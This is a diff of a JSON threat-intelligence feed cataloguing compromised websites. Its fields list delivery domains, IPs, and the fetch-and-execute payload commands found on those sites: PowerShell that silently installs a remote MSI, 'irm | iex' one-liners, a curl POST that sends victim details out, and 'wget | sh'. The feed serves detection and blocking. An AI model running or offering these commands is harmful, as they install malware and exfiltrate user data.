@@ -1,5 +1,199 @@
 [
   {
+    "UrlDomain": "www.romareloaded.com",
+    "DeliveryUrl": [
+      "rosrefurboss.com",
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "31.11.35.105"
+    ],
+    "Related": [
+      {
+        "Value": "https://rosrefurboss.com/inline.php",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxpk25jv00tg0omlynie99j5",
+    "ScannedAt": "2026-12-16T03:12:54.256000+00:00"
+  },
+  {
+    "UrlDomain": "adplaw.com",
+    "DeliveryUrl": [
+      "workbrfr.com"
+    ],
+    "PayloadUrl": [
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "141.193.213.10"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iex(irm nersdeoyioyrpr[.]com/h)",
+    "ResolvedDownloadUrl": [
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxpjzium00s60omlp7f2zehf",
+    "ScannedAt": "2026-12-16T03:10:51.456000+00:00"
+  },
+  {
+    "UrlDomain": "bravohomes.es",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/70e20245b0337806"
+    ],
+    "IP": [
+      "217.160.0.128"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=2460581feb1b93e0e60609fb54e6a75d37314e296e1c2afd&amp;_v=29956508",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/70e20245b0337806'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/70e20245b0337806"
+    ],
+    "ReportId": "cmxpjwt8h00n00omlc81kkkya",
+    "ScannedAt": "2026-12-16T03:08:44.944000+00:00"
+  },
+  {
+    "UrlDomain": "webperfology.kinsta.cloud",
+    "DeliveryUrl": [
+      "script.google.com",
+      "browser.older-codes.beer",
+      "claude-flare-verification.vercel.app",
+      "2fwebperfology.kinsta.cloud"
+    ],
+    "PayloadUrl": [
+      "https://claude-flare-verification.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://claude-flare-verification.vercel.app/win",
+      "https://claude-flare-verification.vercel.app/mac"
+    ],
+    "IP": [
+      "162.159.135.42"
+    ],
+    "Related": [
+      {
+        "Value": "https://vivid-sail-badger-zoor.pro/t.js?site=c0f267170abf5e4c4e6e06b8fa2b572b",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "curl -sL -d \"id=c8a7c524-6ed1-4812-9bf8-3a49d86447a0&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwebperfology[.]kinsta[.]cloud%2F&os=Linux%20x86_64&lastVisitAt=2026-12-16T03%3A08%3A02.757Z&lastShellAt=2026-12-16T03%3A08%3A02.757Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://claude-flare-verification[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://claude-flare-verification.vercel.app/lin"
+    ],
+    "ReportId": "cmxpjw5wj00lo0omlrljyo82m",
+    "ScannedAt": "2026-12-16T03:08:14.722000+00:00"
+  },
+  {
+    "UrlDomain": "puma-shop.dk",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "94.231.109.93"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmxpjvodr00l60omlkpv6d8c2",
+    "ScannedAt": "2026-12-16T03:07:52.076000+00:00"
+  },
+  {
+    "UrlDomain": "www.ustremblaytt.fr",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba",
+      "https://www.ustremblaytt.fr/"
+    ],
+    "IP": [
+      "109.234.160.39"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba"
+    ],
+    "ReportId": "cmxpjvh1o00kc0omlired8f6i",
+    "ScannedAt": "2026-12-16T03:07:42.533000+00:00"
+  },
+  {
+    "UrlDomain": "sejuris.com.br",
+    "DeliveryUrl": [
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "162.241.2.202"
+    ],
+    "Related": [
+      {
+        "Value": "https://images.unsplash.com/photo-1521587760476-6c12a4b040da?ixid=m3w0mzuxnjf8mhwxfhnlyxjjahwzfhxsyxd8zw58mhx8fhwxnzuznzu5mziwfda&amp;ixlib=rb-4.1.0&amp;orientation=landscape?fit=crop&amp;crop=entropy%2cfaces&amp;auto=format%2ccompress&amp;w=1280",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxpjt85q00io0omli1gg0wks",
+    "ScannedAt": "2026-12-16T03:05:57.736000+00:00"
+  },
+  {
+    "UrlDomain": "safelook.com.br",
+    "DeliveryUrl": [
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "104.21.59.186"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxpjt33f00ha0oml1flrjur7",
+    "ScannedAt": "2026-12-16T03:05:51.138000+00:00"
+  },
+  {
     "UrlDomain": "scorpionlegal.net",
     "DeliveryUrl": [
       "rosrefurboss.com",
@@ -824,48 +1018,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxo5byjt15pe0omln1hv5gd8",
     "ScannedAt": "2026-12-15T03:32:51.315000+00:00"
-  },
-  {
-    "UrlDomain": "exponent.com.sg",
-    "DeliveryUrl": [
-      "1trues.com"
-    ],
-    "PayloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "IP": [
-      "43.245.109.99"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "ReportId": "cmxo4jjhc15i40omlal9rmes4",
-    "ScannedAt": "2026-12-15T03:10:45.431000+00:00"
-  },
-  {
-    "UrlDomain": "igm.mat.br",
-    "DeliveryUrl": [
-      "1trues.com"
-    ],
-    "PayloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "https://images.unsplash.com/photo-1448932223592-d1fc686e76ea?ixid=m3w0mzuxnjf8mhwxfhnlyxjjahwxmnx8b25saw5ljtiwzwr1y2f0aw9ufgvufdb8fhx8mtc1mzk4ntq5nxww&amp;ixlib=rb-4.1.0&amp;orientation=landscape?fit=crop&amp;crop=entropy%2cfaces&amp;auto=format%2ccompress&amp;w=1280",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "ReportId": "cmxo4h17m15he0omlct1dlqay",
-    "ScannedAt": "2026-12-15T03:08:48.425000+00:00"
   }
 ]
